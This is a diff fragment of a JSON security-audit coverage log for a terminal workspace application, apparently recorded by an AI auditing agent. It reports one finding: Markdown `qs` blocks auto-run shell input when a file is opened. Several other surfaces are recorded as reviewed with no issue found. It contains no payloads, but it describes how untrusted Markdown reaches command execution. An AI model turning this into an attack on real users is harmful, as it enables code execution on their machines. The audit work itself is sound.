+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Markdown `qs` quickshell block auto-seeding (workspace/quickshell/host.rs + terminal_view/quickshell)",
+      "risk_area": "Untrusted Markdown content leading to command execution",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Confirmed dynamically with the crate's headless UI test window: opening a project note or any Markdown file containing a multi-line `qs` block created a PTY shell and raw-wrote the block text; the embedded newline submitted the first line and created a marker before any Enter. Both master-note and file paths auto-create quickshells on open; `write_input` does raw `write_raw`. Filed as vuln-0019.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 14:16:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/fsutil atomic write helpers (reserve_temp, replace_atomic, write_atomic, options)",
+      "risk_area": "Temp-file predictability/collisions, symlink races, permission preservation, parent creation",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "Reviewed fsutil/lib.rs end-to-end: temporary names include pid + process-wide atomic sequence + attempt and are opened with create_new (O_EXCL), so existing files/symlinks are not followed; rename replaces a symlink target itself rather than following it; exact modes are applied after creation; failures remove temp files; parent_mode/create_parents only act on caller-supplied paths and are not attacker-controlled in workspace callers. Ran `cargo test -p fsutil --offline` (14 passed). No exploitable temp/symlink or permission bug found.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 14:16:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/auto EventBus, EventFilter and event catalog",
+      "risk_area": "Regex ReDoS/panic from event filters, field spoofing, subscription isolation",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "EventFilter uses `regex::Regex` (linear-time, compile errors returned as Result; no catastrophic backtracking), matches typed Event enum fields, and each Subscription owns an isolated per-subscriber queue keyed by unique id; output lines are bounded drop-oldest while lifecycle events are typed app-generated. Ran `cargo test -p auto --offline` (all passed). The unbounded lifecycle queue is a documented design trade-off requiring a stalled approved subscriber; no cross-plugin or untrusted-input exploit was confirmed in this scope.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 14:16:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Remote file mirroring and write-through (remote_fs.rs, workspace/remote.rs)",
+      "risk_area": "Remote-host path traversal and local write outside mirror cache",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "`mirror_path_under` rejects Component::ParentDir, RootDir, and Prefix and confines all mirrors under `<data_dir>/remote/<sanitized-host>-<fnv>/root|tilde`; hostile remote listings and `open_remote_file` both use it, while other remote paths are only sent back to the remote host. Local write-through sinks are keyed by exact mirror path and only upload bytes via the remote agent. No escape found.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 14:16:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "SSH host config parsing and ssh argv construction (ssh.rs, workspace/ssh.rs)",
+      "risk_area": "Argument injection via Host aliases / socket path",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "`parse_hosts` rejects empty aliases, `-`-prefixed aliases (`alias.starts_with('-')`), wildcards (`*`, `?`), and `!` patterns before hosts enter the UI; `remote_command` uses a fixed argv (`-tt -S <hashed socket> ...` then host), and `control_socket` hashes the alias into a fixed-length `.sock` name in an owner-only directory (XDG_RUNTIME_DIR branch). Session restore explicitly skips `SpaceId::Remote`. Host aliases are from user ~/.ssh/config (trusted boundary); no untrusted-repo/remote argv injection found. Note the `/tmp/voidterm-<pid>/ssh` fallback hardening concern is tracked separately in vuln-0024.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 14:16:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "File tree mutations and prompts (workspace/tree/**)",
+      "risk_area": "Path traversal via entry names, symlink deletion/follow, copy/move outside tree, TOCTOU",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "`validate_tree_name` rejects empty names, `.`, `..`, `/`, and NUL; `new_folder`/`rename` join one validated component onto the parent; delete uses `symlink_metadata` so symlinks are removed as links (`remove_file`) rather than following directory targets; copy/move use `symlink_metadata` and recreate symlinks as links; paste/drop guard copying a directory into itself and avoid overwriting existing destinations. Local same-user TOCTOU races are not a trust boundary. No traversal or unintended symlink-following write found.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 14:16:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Workspace external tool invocations (rg search, git status, xdg-open, notify-send)",
+      "risk_area": "Argument injection from untrusted file names, paths or terminal titles",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "ripgrep invocation uses `--` before the user query and passes the root as flagless positional data; `git --no-optional-locks -C <absolute repo> status ...` is fixed argv with the path as -C's value; `xdg-open` is called with absolute tree paths or URI schemes allowlisted to http/https/file/ssh/ftp/mailto; notify-send passes summary/body as individual argv elements after options and, although a leading `-` in OSC 9/777 text can be parsed as a notify-send option (no `--` terminator), notify-send's option set provides no command execution or arbitrary file-write capability, so the sink is not security-relevant. No command injection found.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 14:16:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    }
+  ],
+  "gaps": [
+    {
+      "kind": "unrecorded_risk_class",
+      "risk_area": "mass assignment",
+      "detail": "Agent(s) Plugin Capability Agent were assigned the 'mass_assignment' skill, but no coverage entry records this class being assessed. Treat it as unexamined, not as clean."
+    }
+  ]
+}
